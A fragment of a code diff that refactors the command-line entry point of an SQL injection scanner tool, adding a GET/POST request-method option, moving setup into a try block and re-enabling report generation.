+        default=DEFAULT_REQUEST,
+        type=str.upper,
+        choices=("GET", "POST"),
+        metavar="REQUEST",
+        help=f"type of request (default {DEFAULT_REQUEST})",
+    )
     return parser.parse_args(argv)
 
-def main(argv=None) -> int:
-    configure_logging(logging.DEBUG)
-    args = parse_args(argv)
 
-    # Create scanner instance
+def main(argv=None) -> int:
     try:
+        configure_logging(logging.DEBUG)
+        args = parse_args(argv)
+
+        # Create scanner instance
         scanner = SQLInjectionScanner(args.url, args.o, args.X)
         # Run scan
-        findings:list[Finding] = scanner.scan()
+        findings: list[Finding] = scanner.scan()
 
         # Generate report
-        # scanner.generate_report(findings)
+        scanner.generate_report(findings)
     except KeyboardInterrupt:
         log.warning("interrupted by user")
         return 130
     return 0
+
 
 if __name__ == "__main__":
     sys.exit(main())
